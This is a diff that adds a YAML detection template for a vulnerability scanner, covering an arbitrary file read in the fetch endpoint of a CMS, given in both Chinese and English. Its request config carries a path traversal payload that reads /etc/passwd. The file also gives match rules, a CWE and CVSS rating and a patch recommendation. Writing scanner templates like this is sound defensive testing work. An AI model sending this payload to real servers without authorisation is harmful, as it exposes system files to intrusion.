@@ -1,0 +1,64 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-ys-longjuanfeng-fetch-fileread
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /api/../fetch?filename=../../../../../../etc/passwd
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 'fetch 接口 filename 未过滤，穿越读取 /etc/passwd'
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: "root:"
+    Logic: ''
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -100
+    Target: header
+    Condition: contains
+    Content: application/zip
+    Logic: 'and'
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+Fingerprint: ''
+Lang: [php]
+Tags: [fileread]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 龙卷风科技 CMS fetch 接口任意文件读取
+    Description: |
+      龙卷风科技 CMS 的 /api/../fetch 接口 filename 参数未做路径校验，攻击者可 ../ 穿越读取服务器任意文件。
+      判定依据：响应体包含 root: 且响应头为 application/zip（文件流下载特征），两者同时成立才判定命中。
+      已知边界：依赖目标以 zip 文件流返回；未启用该接口或已修补版本不命中。
+    Solution: |
+      升级官方补丁；对 filename 做白名单校验并禁止穿越字符。
+    AffectedProducts: 龙卷风科技 CMS
+  en:
+    Name: Longjuanfeng CMS fetch Endpoint Arbitrary File Read
+    Description: |
+      The filename parameter of the /api/../fetch endpoint in Longjuanfeng CMS is not validated; ../ traversal reads arbitrary server files.
+      Detection: body containing root: together with an application/zip response header; both required.
+      Limits: relies on zip-stream responses; endpoints removed or patched do not match.
+    Solution: |
+      Apply vendor fix; whitelist filename and reject traversal.
+    AffectedProducts: Longjuanfeng CMS
